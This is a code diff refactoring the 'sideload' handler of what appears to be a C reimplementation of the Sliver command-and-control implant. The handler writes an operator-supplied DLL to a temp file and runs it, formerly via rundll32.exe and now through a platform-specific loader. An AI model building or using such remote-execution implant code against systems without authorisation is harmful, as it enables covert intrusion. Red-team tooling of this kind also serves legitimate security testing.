@@ -3,6 +3,7 @@
 #include "sliver/unsupported.h"
 #include "sliver/tempfile.h"
 #include "sliver/ssh.h"
+#include "sliver/sideload.h"
 #include "handlers/handlers.h"
 #include "sliver/runtime.h"
 
@@ -1277,14 +1278,11 @@ static int handle_sideload(const sliver_envelope_t *req, sliver_buf_t *out) {
   size_t data_len = 0;
   char entry[128];
   char path[512];
-#if defined(_WIN32)
-  char target[640];
-  const char *argv[3];
   sliver_buf_t captured;
   sliver_buf_t stderr_buf;
   uint32_t pid = 0;
   uint32_t status = 0;
-#endif
+  int loader_rc;
   sliver_reader_t r;
   uint32_t field, wire;
 
@@ -1320,27 +1318,23 @@ static int handle_sideload(const sliver_envelope_t *req, sliver_buf_t *out) {
   if (sliver_temp_write(".dll", data, data_len, path, sizeof(path)) != 0) {
     return sliver_empty_response_encode(out, "sideload: cannot write the library");
   }
-#if !defined(_WIN32)
-  /* No LoadLibrary equivalent worth faking here: report it instead of silently "succeeding". */
-  (void)remove(path);
-  return sliver_empty_response_encode(out, "sideload: not implemented on this platform");
-#else
-  (void)snprintf(target, sizeof(target), "%s,%s", path, entry[0] != 0 ? entry : "DefaultEntry");
-  argv[0] = "rundll32.exe";
-  argv[1] = target;
-  argv[2] = NULL;
   sliver_buf_init(&captured);
   sliver_buf_init(&stderr_buf);
-  if (sliver_proc_exec(argv[0], argv + 1, 1, 1, &captured, &stderr_buf, &pid, &status, 0, NULL, 0) !=
-      0) {
-    (void)remove(path);
+  /* Which loader exists is a platform fact; src/platform/<os>/sideload.c decides. */
+  loader_rc = sliver_sideload_run(path, entry, &captured, &stderr_buf, &pid, &status);
+  (void)remove(path);
+  if (loader_rc == SLIVER_SIDELOAD_UNSUPPORTED) {
     sliver_buf_free(&captured);
     sliver_buf_free(&stderr_buf);
-    return sliver_empty_response_encode(out, "sideload: could not start rundll32");
+    return sliver_empty_response_encode(out, "sideload: not implemented on this platform");
   }
-  (void)remove(path);
-  LOG_DEBUG("rpc: sideload ran in pid %u (status %u, %u bytes)", (unsigned)pid, (unsigned)status,
-            (unsigned)captured.len);
+  if (loader_rc != SLIVER_SIDELOAD_OK) {
+    sliver_buf_free(&captured);
+    sliver_buf_free(&stderr_buf);
+    return sliver_empty_response_encode(out, "sideload: could not start the loader");
+  }
+  LOG_DEBUG("rpc: sideload ran in pid %u (status %u, %u bytes)", (unsigned)pid,
+            (unsigned)status, (unsigned)captured.len);
   if (sliver_buf_put_string(out, 1, (const char *)captured.data) != 0) {
     sliver_buf_free(&captured);
     sliver_buf_free(&stderr_buf);
@@ -1349,7 +1343,6 @@ static int handle_sideload(const sliver_envelope_t *req, sliver_buf_t *out) {
   sliver_buf_free(&captured);
   sliver_buf_free(&stderr_buf);
   return 0;
-#endif
 }
 
 
